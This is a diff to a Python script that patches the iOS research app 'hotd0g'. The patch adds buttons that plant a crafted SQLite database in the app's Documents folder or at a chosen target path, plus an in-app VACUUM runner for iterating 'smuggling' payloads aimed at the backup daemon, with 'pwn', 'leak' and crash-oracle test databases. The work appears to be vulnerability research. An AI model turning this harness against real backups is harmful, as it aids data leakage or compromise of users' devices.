@@ -1,6 +1,10 @@
 #!/usr/bin/env python3
 """
-patch_hotd0g.py - add a test-only "Write benign_smuggle.db" button to hotd0g.
+patch_hotd0g.py - add the test-only SQLite buttons to hotd0g:
+  * "Write benign_smuggle.db to Documents" / "Delete benign_smuggle.db"
+  * "Write test DB to Target Path" / "Delete test DB at Target Path"
+  * "Run VACUUM test (Documents)" : in-app VACUUM oracle (payload iteration
+    without a Windows backup cycle; NOT a proof of what backupd does)
 
 Usage:
     python3 patch_hotd0g.py [path-to-hotd0g-source]
@@ -14,21 +18,25 @@ If omitted, the script tries research/upstream/hotd0g/poc/hotd0g next to this
 file (workspace layout).
 
 What it changes (3 files, originals saved as *.pre-smuggle-test.bak):
-  * Hotd0gShim.h : declares hd_write(NSString *path, NSData *data)
+  * Hotd0gShim.h : declares hd_write(NSString *path, NSData *data) and
+    hd_vacuum_test(NSString *path)
   * Hotd0gShim.m : implements hd_write() with open(O_WRONLY|O_CREAT|O_TRUNC)+write
-  * ContentView.swift : adds a "Test SQLite (VACUUM smuggling)" section with
-      - "Write benign_smuggle.db to Documents"  (writes the embedded base64 DB
-        into the app's own Documents folder: .../Containers/Data/Application/
-        <UUID>/Documents/benign_smuggle.db, always writable by the app itself)
-      - "Delete benign_smuggle.db"
-    and embeds lab/tests/benign_smuggle.db as base64 (BENIGN_SMUGGLE_B64).
+    and hd_vacuum_test() (dlopen'd /usr/lib/libsqlite3.dylib: READONLY open,
+    "VACUUM main INTO <path>.vacuum", reopen the output copy with
+    writable_schema=ON, read pwn and leak rows, delete the copy)
+  * ContentView.swift : adds a "Test SQLite (VACUUM smuggling)" section with the
+    buttons and embeds lab/tests/benign_smuggle.db as base64 (BENIGN_SMUGGLE_B64).
 The DB is benign: during a backup, VACUUM only executes SELECT 42 to create a
 table pwn(v) in the compacted copy.  No memory-corruption content (no FTS5).
 The source tree is NOT modified in place unless you pass its path; a copy of
 the upstream repo can be patched freely.  hotd0g is GPL-3.0: this patch is
 offered under the same license.
+
+Upgrade: re-running the script on a tree patched with an older version (Test B
+v2, without the VACUUM runner) adds the missing runner pieces only (idempotent).
 """
 import os
+import re
 import shutil
 import sys
 
@@ -49,7 +57,7 @@ SECTION = '''
                 // END benign-smuggle test
 '''
 
-FUNCS = '''    // BEGIN benign-smuggle test
+FUNCS_CORE = '''    // BEGIN benign-smuggle test
     // Test-only: write a crafted SQLite DB into THIS app's own Documents folder.
     // The DB is benign: during backup VACUUM it only runs SELECT 42.
     func writeBenignSmuggleDB() {
@@ -97,10 +105,10 @@ FUNCS = '''    // BEGIN benign-smuggle test
             return
         }
         let r = asDict(hd_write(p, data))
-        console.append("test db@target: write ok=\\(r.bool(\"ok\")) errno=\\(r[\"errnoValue\"] ?? \"?\") bytes=\\(r[\"size\"] ?? \"?\")")
+        console.append("test db@target: write ok=\\(r.bool("ok")) errno=\\(r["errnoValue"] ?? "?") bytes=\\(r["size"] ?? "?")")
         console.append("test db@target: path=\\(p)")
         let st = asDict(hd_status(p))
-        console.append("test db@target: exists=\\(st.bool(\"exists\")) size=\\(st[\"size\"] ?? \"?\") writable=\\(st.bool(\"writable\"))")
+        console.append("test db@target: exists=\\(st.bool("exists")) size=\\(st["size"] ?? "?") writable=\\(st.bool("writable"))")
     }
 
     func deleteSmuggleDBAtTargetPath() {
@@ -113,31 +121,34 @@ FUNCS = '''    // BEGIN benign-smuggle test
         }
     }
 
-    // Run VACUUM locally on a written test DB (same sqlite code path backupd
-    // uses) and print the smuggled results — payload iteration without a
-    // Windows backup cycle. The crash oracle is never vacuumed here.
+'''
+
+RUN_FUNC = '''    // Run VACUUM locally on the written test DB: READONLY source, "VACUUM main
+    // INTO <name>.vacuum" (same sqlite path as backupd), then read the smuggled
+    // results with writable_schema=ON in the output copy (deleted afterwards).
+    // Payload iteration without a Windows backup cycle; the source DB is not
+    // modified. The crash oracle is never vacuumed here.
     func runVacuumTest() {
         let docs = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask)[0]
-        var found = false
-        for n in ["benign_smuggle.db", "testc_leak.db"] {
-            let p = docs.appendingPathComponent(n).path
-            guard asDict(hd_status(p)).bool("exists") else { continue }
-            found = true
-            let r = asDict(hd_vacuum_test(p))
-            console.append("test vac: file=\\(p)")
-            console.append("test vac: open ok=\\(r.bool("ok")) rc=\\(r["openRc"] ?? "?")")
-            console.append("test vac: VACUUM rc=\\(r["vacuumRc"] ?? "?") err=\\(r["vacuumErr"] ?? "-")")
-            console.append("test vac: pwn=\\(r["pwn"] ?? "?")")
-            console.append("test vac: leak=\\(r["leak"] ?? "?")")
+        let p = docs.appendingPathComponent("benign_smuggle.db").path
+        if p.contains("crash_rtree") {
+            console.append("test vac: crash oracle — skipped in-app (C2 stays a backup test)")
+            return
         }
-        if asDict(hd_status(docs.appendingPathComponent("testc_crash_rtree.db").path)).bool("exists") {
-            console.append("test vac: note: testc_crash_rtree.db present — never vacuumed here (C2/backup protocol only)")
+        if !FileManager.default.fileExists(atPath: p) {
+            console.append("test vac: no test db in Documents (\\(p)) — press the Write button first")
+            return
         }
-        if !found {
-            console.append("test vac: no test db in Documents — press a Write button first")
-        }
+        let r = asDict(hd_vacuum_test(p))
+        console.append("test vac: file=\\(p)")
+        console.append("test vac: open ok=\\(r.bool("ok")) rc=\\(r["openRc"] ?? "?") err=\\(r["error"] ?? "-")")
+        console.append("test vac: VACUUM rc=\\(r["vacuumRc"] ?? "?") err=\\(r["vacuumErr"] ?? "-")")
+        console.append("test vac: pwn=\\(r["pwn"] ?? "?")")
+        console.append("test vac: leak=\\(r["leak"] ?? "?")")
     }
-    // END benign-smuggle test
+'''
+
+FUNCS = FUNCS_CORE + RUN_FUNC + '''    // END benign-smuggle test
 
 '''
 
@@ -176,8 +187,12 @@ VACUUM_M = '''
 #pragma mark - benign-smuggle test helper (VACUUM runner, dlopen'd sqlite3)
 
 // Run VACUUM on a test DB and read back the smuggled results — the same sqlite
-// code path backupd uses, executed in-app so payloads can be iterated without
-// a Windows backup cycle. System libsqlite3 is dlopen'd (no link-time change,
+// path backupd uses (open READONLY, "VACUUM main INTO <path>.vacuum"), executed
+// in-app so payloads can be iterated without a Windows backup cycle. The source
+// DB is not modified. The output copy is reopened with writable_schema=ON (a
+// normal open fails on the duplicate pwn names: "malformed database schema
+// (pwn) - table pwn already exists", checked in lab with SQLite 3.54) and is
+// deleted after reading. System libsqlite3 is dlopen'd (no link-time change,
 // same pattern as the dlopen probes above). The crash oracle is never opened.
 static void *g_vac_hs = NULL;
 static int (*g_vac_open)(const char *, void **, int, const char *);
@@ -197,12 +212,13 @@ static NSString *hd_vac_read(void *db, const char *sql) {
     int nr = 0, nc = 0;
     char *err = NULL;
     int rc = g_vac_gettable(db, sql, &res, &nr, &nc, &err);
-    if (err) {
-        NSString *s = [NSString stringWithUTF8String:err];
-        g_vac_free(err);
-        if (rc != 0) return [NSString stringWithFormat:@"error: %@", s ?: @"?"];
+    if (rc != 0 || !res) {
+        NSString *s = err ? [NSString stringWithUTF8String:err] : nil;
+        if (err) g_vac_free(err);
+        if (res) g_vac_freetable(res);
+        return [NSString stringWithFormat:@"error: %@", s ?: @"query failed"];
     }
-    if (rc != 0 || !res) return @"query failed";
+    if (err) g_vac_free(err);
     NSMutableArray *rows = [NSMutableArray array];
     for (int i = 1; i <= nr; i++) {  // row 0 = column headers
         const char *cell = res[i * nc];
@@ -227,27 +243,56 @@ NSDictionary *hd_vacuum_test(NSString *path) {
             g_vac_errmsg = (const char *(*)(void *))dlsym(g_vac_hs, "sqlite3_errmsg");
         }
     }
-    if (!g_vac_hs || !g_vac_open || !g_vac_exec || !g_vac_close || !g_vac_gettable || !g_vac_freetable || !g_vac_errmsg)
+    if (!g_vac_hs || !g_vac_open || !g_vac_exec || !g_vac_close || !g_vac_gettable || !g_vac_freetable || !g_vac_free || !g_vac_errmsg)
         return @{ @"ok": @NO, @"error": @"sqlite3 dlopen/dlsym failed" };
+    NSString *out = [NSString stringWithFormat:@"%s.vacuum", p];
+    const char *op = out.fileSystemRepresentation;
+    unlink(op);
     void *db = NULL;
-    int rc = g_vac_open(p, &db, 2 /* SQLITE_OPEN_READWRITE */, NULL);
-    if (rc != 0) {
+    int rc = g_vac_open(p, &db, 1 /* SQLITE_OPEN_READONLY */, NULL);
+    if (rc != 0 || !db) {
         NSString *msg = (db && g_vac_errmsg) ? [NSString stringWithUTF8String:g_vac_errmsg(db)] : nil;
         if (db) g_vac_close(db);
-        return @{ @"ok": @NO, @"openRc": @(rc), @"error": msg ?: @"open failed" };
+        return @{ @"ok": @NO, @"openRc": @(rc), @"vacuumRc": @(-1), @"vacuumErr": @"-",
+                  @"pwn": @"-", @"leak": @"-", @"error": msg ?: @"open failed" };
     }
+    NSMutableString *esc = [NSMutableString string];
+    for (const char *q = op; *q; q++) {
+        if (*q == '\\'') [esc appendString:@"''"]; else [esc appendFormat:@"%c", *q];
+    }
+    NSString *sql = [NSString stringWithFormat:@"VACUUM main INTO '%@'", esc];
     char *err = NULL;
-    rc = g_vac_exec(db, "VACUUM;", hd_vac_dummy_cb, NULL, &err);
+    rc = g_vac_exec(db, sql.UTF8String, hd_vac_dummy_cb, NULL, &err);
     NSString *vErr = @"-";
-    if (err) {
+    if (err && *err) {
         vErr = [NSString stringWithUTF8String:err] ?: @"?";
-        g_vac_free(err);
     }
-    NSString *pwn = hd_vac_read(db, "SELECT v FROM pwn");
-    NSString *leak = hd_vac_read(db, "SELECT v FROM leak");
+    if (err) g_vac_free(err);
     g_vac_close(db);
+
+    NSString *pwn = @"-";
+    NSString *leak = @"-";
+    struct stat st;
+    if (rc == 0 && stat(op, &st) == 0 && st.st_size > 0) {
+        void *db2 = NULL;
+        int rc2 = g_vac_open(op, &db2, 2 /* SQLITE_OPEN_READWRITE */, NULL);
+        if (rc2 == 0 && db2) {
+            g_vac_exec(db2, "PRAGMA writable_schema=ON", hd_vac_dummy_cb, NULL, NULL);
+            pwn = hd_vac_read(db2, "SELECT v FROM pwn ORDER BY rowid");
+            leak = hd_vac_read(db2, "SELECT v FROM leak ORDER BY rowid");
+            g_vac_close(db2);
+        } else {
+            if (db2) g_vac_close(db2);
+            pwn = @"open of VACUUM output failed";
+            leak = pwn;
+        }
+    } else if (rc == 0) {
+        pwn = @"no VACUUM output file";
+        leak = pwn;
+    }
+    unlink(op);
     return @{
-        @"ok": @YES,
+        @"ok": @(rc == 0),
         @"openRc": @0,
         @"vacuumRc": @(rc),
         @"vacuumErr": vErr,
@@ -256,6 +301,12 @@ NSDictionary *hd_vacuum_test(NSString *path) {
     };
 }
 '''
+
+# --- upgrade anchors (add the VACUUM runner to a tree patched before it existed)
+RUNNER_BUTTON = '                    Button("Run VACUUM test (Documents)") { runVacuumTest() }\n'
+SWIFT_BUTTON_ANCHOR = '                    Button("Delete test DB at Target Path") { deleteSmuggleDBAtTargetPath() }\n'
+H_RUNNER_LINE = 'NSDictionary *hd_vacuum_test(NSString *path);  // benign-smuggle VACUUM runner (dlopen sqlite3)\n'
+H_WRITE_RE = r"NSDictionary \*hd_write\(NSString \*path, NSData \*data\);[^\n]*\n"
 
 
 def find_src(arg):
@@ -284,6 +335,57 @@ def wrap96(s, width=96):
     return "\n".join(s[i:i + width] for i in range(0, len(s), width))
 
 
+def detect_db_name(swift_text):
+    for n in ("testc_crash_rtree.db", "testc_leak.db", "benign_smuggle.db"):
+        if n in swift_text:
+            return n
+    return "benign_smuggle.db"
+
+
+def ensure_runner(src, db_name=None):
+    """Add the VACUUM runner to a Test-B-patched tree that lacks it (idempotent).
+    db_name = embedded DB file name for runVacuumTest() (default: detected).
+    Returns the list of files changed."""
+    changed = []
+    # --- ContentView.swift: button + runVacuumTest()
+    p = os.path.join(src, "ContentView.swift")
+    s = open(p, "r", encoding="utf-8").read()
+    if "runVacuumTest" not in s:
+        if SWIFT_BUTTON_ANCHOR not in s or FUNC_ANCHOR not in s:
+            sys.exit("ERROR: anchors for the VACUUM runner not found in ContentView.swift")
+        name = db_name or detect_db_name(s)
+        backup_once(p)
+        s = s.replace(SWIFT_BUTTON_ANCHOR, SWIFT_BUTTON_ANCHOR + RUNNER_BUTTON, 1)
+        end_anchor = '    // END benign-smuggle test\n\n' + FUNC_ANCHOR
+        if end_anchor not in s:
+            sys.exit("ERROR: END anchor for the VACUUM runner not found in ContentView.swift")
+        s = s.replace(end_anchor, '\n' + RUN_FUNC.replace("benign_smuggle.db", name) + end_anchor, 1)
+        open(p, "w", encoding="utf-8").write(s)
+        changed.append("ContentView.swift")
+    # --- Hotd0gShim.h: declaration
+    p = os.path.join(src, "Hotd0gShim.h")
+    s = open(p, "r", encoding="utf-8").read()
+    if "hd_vacuum_test" not in s:
+        m = re.search(H_WRITE_RE, s)
+        if not m:
+            sys.exit("ERROR: hd_write declaration anchor not found in Hotd0gShim.h")
+        backup_once(p)
+        s = s[:m.end()] + H_RUNNER_LINE + s[m.end():]
+        open(p, "w", encoding="utf-8").write(s)
+        changed.append("Hotd0gShim.h")
+    # --- Hotd0gShim.m: implementation
+    p = os.path.join(src, "Hotd0gShim.m")
+    s = open(p, "r", encoding="utf-8").read()
+    if "hd_vacuum_test" not in s:
+        backup_once(p)
+        if not s.endswith("\n"):
+            s += "\n"
+        s += VACUUM_M
+        open(p, "w", encoding="utf-8").write(s)
+        changed.append("Hotd0gShim.m")
+    return changed
+
+
 def main():
     src = find_src(sys.argv[1] if len(sys.argv) > 1 else None)
     with open(B64_PATH, "r", encoding="ascii") as f:
@@ -301,7 +403,7 @@ def main():
             sys.exit("ERROR: anchor not found in Hotd0gShim.h")
         backup_once(p)
         s = s.replace(H_ANCHOR, H_ANCHOR + "\nNSDictionary *hd_write(NSString *path, NSData *data);  // benign-smuggle test helper"
-                      + "\nNSDictionary *hd_vacuum_test(NSString *path);  // benign-smuggle VACUUM runner (dlopen sqlite3)", 1)
+                      + "\n" + H_RUNNER_LINE.rstrip("\n"), 1)
         open(p, "w", encoding="utf-8").write(s)
         print("patched", p)
 
@@ -339,8 +441,13 @@ def main():
         open(p, "w", encoding="utf-8").write(s)
         print("patched", p)
 
+    # --- upgrade: add the VACUUM runner to a tree patched before it existed
+    vac = ensure_runner(src)
+    if vac:
+        print("VACUUM runner : added to " + ", ".join(vac))
+
     print("done. Rebuild/reinstall hotd0g (e.g. `xtool-beta dev run --scheme hotd0g`),")
-    print("open the app, press 'Write benign_smuggle.db to Documents', check the log.")
+    print("open the app, press 'Write benign_smuggle.db to Documents', then 'Run VACUUM test (Documents)'.")
 
 
 if __name__ == "__main__":
